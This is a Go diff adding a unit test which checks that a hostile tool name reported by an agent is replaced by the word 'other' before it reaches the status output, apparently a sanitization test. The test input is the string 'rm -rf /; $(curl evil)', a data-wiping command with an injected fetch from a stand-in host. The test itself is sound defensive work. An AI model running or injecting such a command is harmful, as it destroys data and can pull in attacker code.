@@ -346,3 +346,20 @@ func TestS4ClaudeToolProgressIsNotProgress(t *testing.T) {
 		t.Fatal("the guard was released by liveness")
 	}
 }
+
+// A tool name outside the closed/sanitized set never reaches the status: a hostile name is reported as the bounded
+// word, not as the received text (#565 optional P3, the runner to status path).
+func TestS4ClaudeHostileToolNameIsNotExported(t *testing.T) {
+	clk := &s4Clock{t: time.UnixMilli(1_700_000_000_000).UTC()}
+	h := newS4Harness(t, clk, nil)
+	x := h.mustSend(1, "do the thing", "key-s4-hostile-01")
+	c := h.next(1)
+	c.emit(h.initLine(1))
+	c.emit(s4ToolUse(1, "toolu_x", "rm -rf /; $(curl evil)"))
+	got := s4Until(t, h, x.ID, "tool object", func(x execution.Execution) bool {
+		return x.Liveness != nil && x.Liveness.Tool != nil
+	})
+	if name := got.Liveness.Tool.ToolName; name != "other" {
+		t.Fatalf("a hostile tool name reached the status as %q", name)
+	}
+}
